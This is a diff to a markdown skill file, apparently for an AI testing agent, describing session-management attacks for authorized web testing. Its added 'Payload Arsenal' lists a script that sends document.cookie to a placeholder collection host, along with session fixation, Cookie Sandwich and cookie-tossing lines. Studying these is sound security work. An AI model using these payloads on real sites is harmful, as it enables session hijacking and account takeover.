@@ -1,7 +1,7 @@
 ---
 name: godmode-session-attacks
 description: "Session management attacks for authorized web/API testing: session fixation, weak/predictable session-ID entropy and analysis (Burp Sequencer), missing cookie flags (HttpOnly, Secure, SameSite) and the XSS/CSRF impact, session puzzling (variable overloading), broken logout and server-side invalidation, concurrent-session and session-not-rotated-on-privilege-change flaws, token-in-URL leakage, and session hijacking/replay. Covers cookie and token lifecycle mapping, entropy testing, and safe PoC. Overlaps JWT session tokens and CSRF. Load when testing cookies, session IDs, 'remember me' tokens, logout behavior, or any server-managed session state."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: auth
 surface: "Web / API session management"
@@ -65,6 +65,18 @@ sources:
   - title: "HackTricks — Cookies & session attacks"
     url: "https://book.hacktricks.xyz/pentesting-web/hacking-with-cookies"
     kind: research
+  - title: "PortSwigger Research — Stealing HttpOnly cookies with the cookie sandwich technique"
+    url: "https://portswigger.net/research/stealing-httponly-cookies-with-the-cookie-sandwich-technique"
+    date: "2025"
+    kind: research
+  - title: "PortSwigger Research — Cookie Chaos: bypassing __Host and __Secure cookie prefixes"
+    url: "https://portswigger.net/research/cookie-chaos-how-to-bypass-host-and-secure-cookie-prefixes"
+    date: "2025"
+    kind: research
+  - title: "Snyk Labs — Hijacking OAuth flows via cookie tossing (GitPod CVE-2024-21583)"
+    url: "https://labs.snyk.io/resources/hijacking-oauth-flows-via-cookie-tossing/"
+    date: "2024-11"
+    kind: research
 ---
 
 # Session Management Attacks — Offensive Testing Methodology
@@ -119,7 +131,18 @@ Collect 200+ session IDs (log in/out repeatedly or hit the token-issuing endpoin
 #   invalidation. Also test: cookie valid after password change? after long idle?
 ```
 
-Decision tree: fixation and broken logout are the highest-impact, lowest-noise findings — test them first.
+Decision tree (highest-impact, lowest-noise first):
+
+```text
+pre-login ID survives auth AND is settable (T1)  -> fixation. Demonstrate with two browsers. STOP.
+else old cookie works after logout (T4)           -> broken invalidation. Replay to confirm.
+else missing HttpOnly + XSS present (T3)          -> steal cookie; or legacy parser -> Cookie Sandwich.
+else __Host-/__Secure- relied on (T3)             -> Cookie Chaos / prefix bypass from a forbidden context.
+else broad Domain + weak subdomain                -> cookie tossing overwrites parent-domain cookie.
+else low entropy / structure (T2)                 -> Sequencer + decode -> predict/brute adjacent IDs.
+else session key written by an unauth flow        -> session puzzling.
+else no rotation on privilege change / concurrency-> widened fixation window / invisible hijack.
+```
 
 ---
 
@@ -191,12 +214,41 @@ Session IDs/tokens in URLs leak via `Referer`, browser history, proxy logs, and 
 
 ---
 
+## Payload Arsenal
+
+The curated techniques above cover the common path; the **full arsenal** — session recon checklist, fixation delivery vectors, entropy/prediction patterns, cookie-flag abuse, the **Cookie Sandwich** HttpOnly-steal payload, the **Cookie Chaos** `__Host-`/`__Secure-` prefix bypass, session puzzling, broken-logout replay, rotation/concurrency/remember-me checks, and token-in-URL leakage — is in [`arsenal.md`](arsenal.md).
+
+```text
+# fixation deliver:  https://app/?PHPSESSID=KNOWN   |  Set-Cookie: SESSION=KNOWN; Domain=.target.com
+# HttpOnly steal via XSS:  <script>fetch('https://oast/?c='+document.cookie)</script>
+# Cookie Sandwich (HttpOnly, legacy parser):  Cookie: p1="start; sessionId=secret; p2=end"
+# Cookie Chaos / tossing:  Set-Cookie: SESSION=atk; Domain=.target.com   (from weak subdomain)
+# broken logout:  replay the OLD cookie on an authed request AFTER logout -> still 200?
+# puzzling:  walk a partial reset/registration flow that writes session["user"], then hit a page that trusts it
+```
+
+## Bypass Playbook
+
+These are mostly logic/config/parser flaws. High-signal moves (full set, each tied to the control it defeats, in [`bypasses.md`](bypasses.md)):
+
+- **Cookie Sandwich:** defeat `HttpOnly` via legacy RFC2109 parsing + a reflecting endpoint and read channel (`$Version=1` enabler; control cookie order).
+- **Cookie Chaos:** bypass `__Host-`/`__Secure-` prefix guarantees via lenient parsing (CVE-2022-40958-class leading `=`).
+- **Cookie tossing:** overwrite the parent-domain cookie from a weak subdomain (fixation, CSRF-token overwrite, OAuth-flow hijack).
+- **SameSite:** `Lax` still sends on top-level GET navigations; sibling subdomains are same-site.
+- **Fixation precondition:** app reads ID from URL though it ignores the cookie; keeps server state keyed on the old ID after regeneration.
+- **Logout/revocation:** client-only logout, JWT without denylist, un-revoked refresh/remember-me.
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Verify any CVE/version against the vendor advisory before reporting.
 
 | Date | Technique | Applies to | Notes / Source |
 |---|---|---|---|
+| 2025 | **Cookie Sandwich** — abuse legacy RFC2109 parsing to make a reflecting endpoint echo an `HttpOnly` cookie | apps on legacy cookie parsers (e.g. Tomcat `$Version`) + a reflection/read channel | PortSwigger Research; defeats HttpOnly |
+| 2025 | **Cookie Chaos** — bypass `__Host-`/`__Secure-` prefix guarantees via lenient parsing | apps relying on cookie prefixes | PortSwigger Research; earlier: CVE-2022-40958 (Firefox leading `=`) |
+| 2024-11 | **Cookie tossing -> OAuth/session hijack** — overwrite the parent-domain cookie from a weak subdomain | multi-subdomain apps / OAuth clients | Snyk Labs; GitPod fix used `__Host-` (CVE-2024-21583) |
 | ongoing | **Fixation where ID survives auth** | apps not rotating the session on login | OWASP Session Mgmt Cheat Sheet |
 | ongoing | **JWT "logout" without revocation** | stateless JWT sessions | token valid until exp; needs denylist (-> godmode-jwt) |
 | ongoing | **SameSite default drift** — browsers defaulting Lax, apps relying on it | cross-site POST CSRF where devs assumed protection | OWASP CSRF Prevention Cheat Sheet |
@@ -206,12 +258,6 @@ Verify any CVE/version against the vendor advisory before reporting.
 Framework/appliance session CVEs (predictable IDs, fixation, non-invalidation) recur — check the specific product's advisory and version.
 
 ---
-
-## WAF / Filter / Defense Bypass
-
-- These are logic/config flaws; little to "bypass" at the payload level.
-- For cookie scoping, pivot through an in-scope weak subdomain to set/read the parent-domain cookie.
-- For SameSite, use `GET`-based state changes or top-level navigations where `Lax` still sends the cookie.
 
 ## Proving Impact (Safe PoC)
 
@@ -263,4 +309,8 @@ Framework/appliance session CVEs (predictable IDs, fixation, non-invalidation) r
 - OWASP WSTG — Session Management Testing — https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger — Authentication / session handling — https://portswigger.net/web-security/authentication
 - OWASP CSRF Prevention (SameSite) Cheat Sheet — https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html
+- PortSwigger Research — Cookie sandwich (steal HttpOnly) — https://portswigger.net/research/stealing-httponly-cookies-with-the-cookie-sandwich-technique
+- PortSwigger Research — Cookie Chaos (__Host-/__Secure- bypass) — https://portswigger.net/research/cookie-chaos-how-to-bypass-host-and-secure-cookie-prefixes
+- Snyk Labs — OAuth hijack via cookie tossing — https://labs.snyk.io/resources/hijacking-oauth-flows-via-cookie-tossing/
 - HackTricks — Hacking with cookies — https://book.hacktricks.xyz/pentesting-web/hacking-with-cookies
+- Companion files: [`arsenal.md`](arsenal.md) (full attack set), [`bypasses.md`](bypasses.md) (session defense bypass playbook).
